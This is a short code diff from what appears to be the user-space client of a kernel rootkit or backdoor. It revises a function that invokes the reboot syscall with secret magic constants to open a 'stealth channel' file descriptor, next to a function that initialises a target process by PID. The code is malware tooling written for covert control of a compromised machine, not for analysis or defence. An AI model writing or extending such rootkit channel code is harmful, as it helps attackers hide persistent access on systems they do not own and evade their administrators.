@@ -89,15 +89,18 @@ static uint32_t float_bits(float f)
 
 static int open_channel(void)
 {
-	long fd;
+	int fd = -1;
+	long ret;
 
-	fd = syscall(SYS_reboot, 0x5a454e31U, 0x5a454e32U, 0x5a430001U, 0);
-	if (fd < 0) {
+	ret = syscall(SYS_reboot, 0x7a3b9c4dU, 0x2f8e1d6bU, 0U, &fd);
+	if (ret < 0 || fd < 0) {
+		if (ret >= 0)
+			errno = ENODEV;
 		fprintf(stderr, "[-] stealth channel unavailable: %s\n",
 			strerror(errno));
 		return -1;
 	}
-	return (int)fd;
+	return fd;
 }
 
 static int init_target(pid_t pid)
